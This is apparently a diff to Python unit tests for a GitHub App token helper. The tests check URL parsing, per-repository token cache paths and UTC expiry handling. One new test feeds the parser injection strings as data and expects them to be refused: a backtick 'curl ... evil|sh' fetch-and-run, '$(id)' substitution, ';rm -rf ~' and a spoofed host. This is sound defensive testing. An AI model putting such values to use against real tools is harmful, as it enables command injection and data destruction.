@@ -14,9 +14,29 @@ ROOT = Path(__file__).resolve().parents[2]
 class AppTokenTests(unittest.TestCase):
     def test_remote_url_forms(self):
         for url in ["https://github.com/acme/app.git", "git@github.com:acme/app.git", "https://github.com/acme/app/\n",
-                    "https://x-access-token:abc@github.com/acme/app"]:
+                    "ssh://git@github.com/acme/app.git"]:
             self.assertEqual(apptoken.repo_from_remote(url), "acme/app", url)
-        self.assertIsNone(apptoken.repo_from_remote("https://example.com/acme/app"))
+
+    def test_anything_but_a_plain_github_url_with_githubs_own_characters_is_refused(self):
+        # The name ends up on the host: in paths and in the token helper's input.
+        for url in ["https://example.com/acme/app",
+                    "https://evil.example/github.com/victim/repo",
+                    "https://x-access-token:abc@github.com/acme/app",
+                    "https://github.com/o/`curl${IFS}evil|sh`",
+                    'https://github.com/x"$(id)"/y',
+                    "https://github.com/o/r.git?x=1",
+                    "https://github.com/o/..",
+                    "https://github.com/o/r;rm -rf ~",
+                    "https://github.com/o/a/b"]:
+            self.assertIsNone(apptoken.repo_from_remote(url), url)
+        self.assertFalse(apptoken.valid_repo("o/r x"))
+        with self.assertRaises(ValueError):
+            apptoken.installation_token("1", "/nonexistent", "o/$(id)")
+
+    def test_a_token_expiry_is_read_as_utc(self):
+        import calendar
+        import time
+        self.assertEqual(calendar.timegm(time.strptime("2026-07-01T12:00:00Z", "%Y-%m-%dT%H:%M:%SZ")), 1782907200)
 
     @unittest.skipUnless(shutil.which("openssl"), "openssl not installed")
     def test_jwt_is_signed_with_the_app_key(self):
@@ -73,7 +93,11 @@ class ProfileTests(unittest.TestCase):
         body = apptoken.request_body("acme/app", profiles.TOKEN_PERMISSIONS["read"])
         self.assertEqual(body, {"repositories": ["app"], "permissions": {"contents": "read", "pull_requests": "write", "issues": "write"}})
         self.assertEqual(profiles.TOKEN_PERMISSIONS["write"]["pull_requests"], "read")
-        self.assertNotEqual(apptoken.cache_path("read"), apptoken.cache_path("write"))
+        read, write = profiles.TOKEN_PERMISSIONS["read"], profiles.TOKEN_PERMISSIONS["write"]
+        # One cache per repository, App and exact permission set.
+        self.assertNotEqual(apptoken.cache_path("o/r", "1", read), apptoken.cache_path("o/r", "1", write))
+        self.assertNotEqual(apptoken.cache_path("o/r", "1", read), apptoken.cache_path("o/s", "1", read))
+        self.assertNotEqual(apptoken.cache_path("o/r", "1", read), apptoken.cache_path("o/r", "1", {"contents": "read"}))
 
     def test_registries_are_not_in_the_base_allowlist(self):
         base = (ROOT / "sandbox/allowlist.txt").read_text()
